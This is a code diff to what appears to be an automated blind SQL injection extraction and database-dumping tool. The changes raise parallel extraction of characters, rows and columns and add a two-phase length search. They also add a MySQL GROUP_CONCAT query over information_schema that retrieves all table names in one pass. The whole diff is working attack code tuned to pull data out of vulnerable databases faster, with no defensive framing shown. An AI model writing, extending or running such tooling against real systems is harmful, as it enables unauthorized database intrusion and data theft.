@@ -374,8 +374,8 @@ class BlindExtractor:
         
         logger.debug(f"Blind extract: '{sql_expr}' length={length}")
         
-        # v3.6.6: Concurrent character extraction (5 positions at a time)
-        _concurrency = getattr(self, '_blind_concurrency', 5)
+        # v7.0 D.5: Concurrent character extraction (8 positions at a time)
+        _concurrency = getattr(self, '_blind_concurrency', 8)
         
         if length > 3 and _concurrency > 1:
             # Parallel extraction for strings longer than 3 chars
@@ -409,9 +409,14 @@ class BlindExtractor:
             return "".join(result)
 
     async def _extract_length(self, sql_expr: str, max_len: int) -> int:
-        """Determine the length of a SQL string expression via binary search."""
+        """Determine the length of a SQL string expression via binary search.
+
+        v7.0 D.5: Uses two-phase approach — quick check if length ≤ 64 first
+        (covers >90% of db names, table names, column values) before searching
+        the full range.  Saves ~3 requests on average for short strings.
+        """
         dbms = self.sqli.dbms or "mysql"
-        
+
         if dbms in ("mysql", "", "postgresql", "sqlite"):
             len_func = f"LENGTH({sql_expr})"
         elif dbms == "mssql":
@@ -420,7 +425,12 @@ class BlindExtractor:
             len_func = f"LENGTH({sql_expr})"
         else:
             len_func = f"LENGTH({sql_expr})"
-        
+
+        # D.5: Quick short-string check — most values are ≤64 chars
+        if max_len > 64:
+            if not await self.check_condition(f"{len_func}>=65"):
+                max_len = 64  # Narrow search range
+
         # Binary search for length
         low, high = 0, max_len
         while low < high:
@@ -430,7 +440,7 @@ class BlindExtractor:
                 low = mid
             else:
                 high = mid - 1
-        
+
         return low
 
     async def _extract_char(self, sql_expr: str, position: int) -> Optional[str]:
@@ -652,8 +662,8 @@ class BlindDumper:
         self.max_columns = max_columns
         self.max_string_len = max_string_len
         self.timeout = timeout
-        self._row_concurrency = 8   # v5.0: Parallel rows per table
-        self._col_concurrency = 6   # v5.0: Parallel columns per row
+        self._row_concurrency = 10  # v7.0 D.5: Parallel rows per table (was 8)
+        self._col_concurrency = 8   # v7.0 D.5: Parallel columns per row (was 6)
         self._compiled_table_patterns = [re.compile(p, re.I) for p in self.TARGET_TABLE_PATTERNS]
         self._compiled_column_patterns = [re.compile(p, re.I) for p in self.TARGET_COLUMN_PATTERNS]
 
@@ -841,7 +851,28 @@ class BlindDumper:
 
     async def _enumerate_tables(self, ext: BlindExtractor, dbms: str,
                                  db_name: str) -> List[str]:
-        """Enumerate all table names in the current database."""
+        """Enumerate all table names in the current database.
+
+        v7.0 D.5: On MySQL/MariaDB, first attempts GROUP_CONCAT to grab all
+        table names in a single extraction (≤1024 chars).  If the server
+        allows it this saves dozens of round-trips vs one-by-one enumeration.
+        """
+        # D.5: MySQL batch table extraction via GROUP_CONCAT
+        if dbms in ("mysql", ""):
+            try:
+                batch = await ext.extract_string(
+                    "(SELECT GROUP_CONCAT(table_name SEPARATOR ',') "
+                    "FROM information_schema.tables WHERE table_schema=database())",
+                    max_len=1024,
+                )
+                if batch and ',' in batch:
+                    tables = [t.strip() for t in batch.split(',') if t.strip()]
+                    if tables:
+                        logger.info(f"[D.5] GROUP_CONCAT batch: {len(tables)} tables")
+                        return tables
+            except Exception as e:
+                logger.debug(f"[D.5] GROUP_CONCAT batch failed, falling back: {e}")
+
         # First get table count
         if dbms in ("mysql", ""):
             count_expr = (
